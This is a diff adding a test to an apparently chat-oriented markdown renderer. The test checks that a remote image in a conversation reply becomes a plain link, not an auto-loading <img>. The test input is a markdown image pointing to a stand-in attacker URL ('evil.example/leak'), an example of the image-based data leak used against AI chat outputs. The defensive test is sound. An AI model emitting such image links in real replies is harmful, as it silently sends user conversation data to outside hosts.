@@ -196,3 +196,10 @@ test("流式输出带公式的文字，拼起来和整段渲染的一样", () =>
   const text = ["开头 $a$ 和 $$b$$。", "", "$$", "\\sum_{i=1}^n i", "= \\frac{n(n+1)}{2}", "$$", "", "\\[ x \\]", "", "结尾 \\(y` z\\)"].join("\n");
   for (const size of [1, 4, 13]) feed(text, size);
 });
+
+test("对话里的远程图片改成外链，不静默外发请求；文件预览保留 img", () => {
+  const reply = renderMarkdown("![exfil](https://evil.example/leak?x=1)");
+  expect(reply).not.toContain("<img");
+  expect(reply).toContain('href="https://evil.example/leak?x=1"');
+  expect(renderMarkdownFile("![pic](https://example.com/a.png)")).toContain('<img src="https://example.com/a.png"');
+});
